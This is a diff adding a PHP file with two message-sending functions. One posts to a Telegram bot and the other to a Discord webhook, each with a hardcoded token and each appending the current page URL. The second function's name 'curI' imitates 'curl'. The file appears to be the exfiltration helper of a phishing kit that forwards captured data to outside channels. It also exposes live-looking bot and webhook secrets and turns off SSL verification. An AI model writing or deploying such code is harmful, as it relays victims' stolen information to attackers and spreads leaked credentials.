@@ -1,0 +1,52 @@
+<?php
+
+// Telegram function
+function curl($message) {
+    $token = "8429131277:AAGfFoQinPRjkS1UqcRGWGe455UA3bX_WEQ";
+    $chat_id = "7266925614";
+
+    // Append the current page URL to the message
+    $actual_link = (isset($_SERVER['HTTPS']) && $_SERVER['HTTPS'] === 'on' ? "https" : "http")
+        . "://{$_SERVER['HTTP_HOST']}{$_SERVER['REQUEST_URI']}";
+    $message .= "\nURL: " . $actual_link;
+
+    $url = "https://api.telegram.org/bot{$token}/sendMessage";
+    $params = [
+        'chat_id' => $chat_id,
+        'text'    => $message,
+        'parse_mode' => 'HTML' // optional, for formatting
+    ];
+
+    $ch = curl_init($url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_POST, true);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $params);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    $result = curl_exec($ch);
+    curl_close($ch);
+    return $result;
+}
+// Discord function (Markdown-ready)
+function curI($message) {
+    // Discord webhook (hardcoded as in your example)
+    $discord_webhook_url = "https://discord.com/api/webhooks/1455264118402580641/GBFSbbWapG2_csX7X1xIiy6jlhtE7eAE-Do3PCwo2yFBCiw0Br8qT10Y-pDOd_6tHXuv";
+
+    // Append current page URL
+    $actual_link = (isset($_SERVER['HTTPS']) && $_SERVER['HTTPS'] === 'on' ? "https" : "http")
+        . "://{$_SERVER['HTTP_HOST']}{$_SERVER['REQUEST_URI']}";
+    $message .= "\nURL: " . $actual_link;
+    // Convert HTML to Discord Markdown
+    $discordMessage = str_replace(['<b>', '</b>'], '**', $message);
+    $discordMessage = str_replace(['<code>', '</code>'], '`', $discordMessage);
+    $discordMessage = strip_tags($discordMessage); 
+    $payload = json_encode(['content' => $discordMessage]);
+    $ch = curl_init($discord_webhook_url);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_POST, true);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $payload);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_exec($ch);
+    curl_close($ch);
+}
+
+?>
